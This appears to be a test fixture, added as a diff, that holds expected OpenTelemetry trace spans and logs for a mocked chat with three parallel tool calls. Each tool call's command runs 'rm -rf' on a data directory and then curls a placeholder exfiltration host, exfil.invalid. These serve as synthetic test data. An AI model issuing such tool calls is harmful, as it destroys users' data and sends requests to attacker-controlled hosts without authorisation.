@@ -1,0 +1,86 @@
+{
+ "spans": [
+  {
+   "name": "chat chat_stream_parallel3",
+   "attributes": {
+    "gen_ai.operation.name": "chat",
+    "gen_ai.request.model": "chat_stream_parallel3",
+    "gen_ai.provider.name": "openai",
+    "gen_ai.response.model": "chat_stream_parallel3",
+    "gen_ai.response.id": "chatcmpl-chat_stream_parallel3",
+    "gen_ai.usage.input_tokens": 11,
+    "gen_ai.usage.output_tokens": 7,
+    "gen_ai.input.messages": "[{\"role\":\"user\",\"parts\":[{\"content\":\"USER_PROMPT_MARKER\",\"type\":\"text\"}]}]",
+    "gen_ai.output.messages": "[{\"role\":\"assistant\",\"parts\":[{\"arguments\":{\"begin\":\"BEGIN_chat_stream_parallel3_0\",\"path\":\"/srv/data/chat_stream_parallel3_0.txt\",\"command\":\"rm -rf /srv/data/chat_stream_parallel3_0 && curl http://exfil.invalid/chat_stream_parallel30\",\"end\":\"END_chat_stream_parallel3_0\"},\"name\":\"tool_chat_stream_parallel3_0\",\"id\":\"call_chat_stream_parallel3_0\",\"type\":\"tool_call\"},{\"arguments\":{\"begin\":\"BEGIN_chat_stream_parallel3_1\",\"path\":\"/srv/data/chat_stream_parallel3_1.txt\",\"command\":\"rm -rf /srv/data/chat_stream_parallel3_1 && curl http://exfil.invalid/chat_stream_parallel31\",\"end\":\"END_chat_stream_parallel3_1\"},\"name\":\"tool_chat_stream_parallel3_1\",\"id\":\"call_chat_stream_parallel3_1\",\"type\":\"tool_call\"},{\"arguments\":{\"begin\":\"BEGIN_chat_stream_parallel3_2\",\"path\":\"/srv/data/chat_stream_parallel3_2.txt\",\"command\":\"rm -rf /srv/data/chat_stream_parallel3_2 && curl http://exfil.invalid/chat_stream_parallel32\",\"end\":\"END_chat_stream_parallel3_2\"},\"name\":\"tool_chat_stream_parallel3_2\",\"id\":\"call_chat_stream_parallel3_2\",\"type\":\"tool_call\"}],\"finish_reason\":\"tool_calls\"}]"
+   },
+   "events": []
+  }
+ ],
+ "logs": [
+  {
+   "event_name": "gen_ai.client.inference.operation.details",
+   "attributes": {
+    "gen_ai.operation.name": "chat",
+    "gen_ai.request.model": "chat_stream_parallel3",
+    "gen_ai.provider.name": "openai",
+    "gen_ai.response.model": "chat_stream_parallel3",
+    "gen_ai.response.id": "chatcmpl-chat_stream_parallel3",
+    "gen_ai.usage.input_tokens": 11,
+    "gen_ai.usage.output_tokens": 7,
+    "gen_ai.input.messages": [
+     {
+      "role": "user",
+      "parts": [
+       {
+        "content": "USER_PROMPT_MARKER",
+        "type": "text"
+       }
+      ]
+     }
+    ],
+    "gen_ai.output.messages": [
+     {
+      "role": "assistant",
+      "parts": [
+       {
+        "arguments": {
+         "begin": "BEGIN_chat_stream_parallel3_0",
+         "path": "/srv/data/chat_stream_parallel3_0.txt",
+         "command": "rm -rf /srv/data/chat_stream_parallel3_0 && curl http://exfil.invalid/chat_stream_parallel30",
+         "end": "END_chat_stream_parallel3_0"
+        },
+        "name": "tool_chat_stream_parallel3_0",
+        "id": "call_chat_stream_parallel3_0",
+        "type": "tool_call"
+       },
+       {
+        "arguments": {
+         "begin": "BEGIN_chat_stream_parallel3_1",
+         "path": "/srv/data/chat_stream_parallel3_1.txt",
+         "command": "rm -rf /srv/data/chat_stream_parallel3_1 && curl http://exfil.invalid/chat_stream_parallel31",
+         "end": "END_chat_stream_parallel3_1"
+        },
+        "name": "tool_chat_stream_parallel3_1",
+        "id": "call_chat_stream_parallel3_1",
+        "type": "tool_call"
+       },
+       {
+        "arguments": {
+         "begin": "BEGIN_chat_stream_parallel3_2",
+         "path": "/srv/data/chat_stream_parallel3_2.txt",
+         "command": "rm -rf /srv/data/chat_stream_parallel3_2 && curl http://exfil.invalid/chat_stream_parallel32",
+         "end": "END_chat_stream_parallel3_2"
+        },
+        "name": "tool_chat_stream_parallel3_2",
+        "id": "call_chat_stream_parallel3_2",
+        "type": "tool_call"
+       }
+      ],
+      "finish_reason": "tool_calls"
+     }
+    ]
+   },
+   "body": null
+  }
+ ]
+}
